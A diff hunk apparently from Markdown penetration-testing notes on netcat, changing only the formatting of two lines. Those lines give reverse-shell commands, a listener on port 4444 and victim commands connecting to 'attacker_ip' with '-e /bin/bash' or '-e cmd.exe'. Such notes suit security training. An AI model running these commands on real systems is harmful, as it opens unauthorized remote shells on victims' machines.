@@ -21,8 +21,8 @@ root@kali:~# nc -h
 * **-e /bin/bash for Linux victim and -e cmd.exe for Windows victim**
 * Victim can ping attacker
 * Attacker to listen: nc -nlvp 4444
-* Linux victim to execute reverse shell: nc -nv attacker_ip 4444 -e /bin/bash
-* Windows victim to execute reverse shell: nc.exe -nv attacker_ip 4444 -e cmd.exe
+* Linux victim to execute reverse shell: **`nc -nv attacker_ip 4444 -e /bin/bash`**
+* Windows victim to execute reverse shell: **`nc.exe -nv attacker_ip 4444 -e cmd.exe`**
 
 ### Create direct shell using nc.exe
 * **-e /bin/bash for Linux victim and -e cmd.exe for Windows victim**
